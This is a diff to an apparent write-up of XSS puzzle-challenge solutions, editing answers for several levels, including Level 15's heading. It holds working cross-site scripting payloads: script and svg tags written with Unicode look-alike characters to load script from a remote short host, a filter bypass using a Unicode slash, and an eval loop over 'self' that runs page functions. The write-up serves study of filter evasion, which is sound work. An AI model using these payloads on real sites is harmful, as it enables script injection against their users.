@@ -389,15 +389,9 @@ The following solution, **23 characters** in length, uses the URL trick shown in
 <ſvg><ſcript/href=//⒕₨>
 ```
  
-The following is a universal solution for all browsers:
+The following is a universal solution for all browsers, requiring **26 characters**:
 ```
 <ſcript/src=//⒕₨></script>
-```
-
-We can have an even shorter version with svg in IE:
-
-```
-<svg><script/href=⒕₨ />
 ```
 
 ### Background Info
@@ -509,10 +503,10 @@ eval(0x258da033.toString(30))(1)
  
 ```
 
-A sneaky way to get the prompt to execute is however to simply solve the level using brute-force. This can be done by looping over top and blindly executing anything. Eventually, the loop will hit the prompt functions whilst iterating over top, execute it and the level is solved:
+A sneaky way to get the prompt to execute is however to simply solve the level using brute-force. This can be done by looping over `self` and blindly executing anything. Eventually, the loop will hit the prompt functions whilst iterating over `self`, execute it and the level is solved:
 
 ```javascript
-for((i)in(top))eval(i)(1) #FIXME
+for((i)in(self))eval(i)(1)
 ```
  
 ### Background Info
@@ -688,11 +682,13 @@ The following is a **94 chars** solution for FF:
 It is however possible to go even further and create a solution that requires significantly less characters and works on MSIE:
 
 ```
-"><ſvg><ſcript/ſrc=/〳⒕₨> #FIXME
+"><ſvg><ſcript/href=/〳⒕₨>
 ```
  
 ### Background Info
  
+While the Base64-based bypass was essentially a lot of engineering work, the true magic is in the MSIE version of this vector. Note that we bypass the check for `//` by using a Unicode representation of the slash. This and other Unicode characters work for that purpose. It has to be the second character only though. The first must be an actial slash (or solidus). 
+
 ## [Level 15]
  
 Like Level 7, also here the input is split into segments separated by the # char.
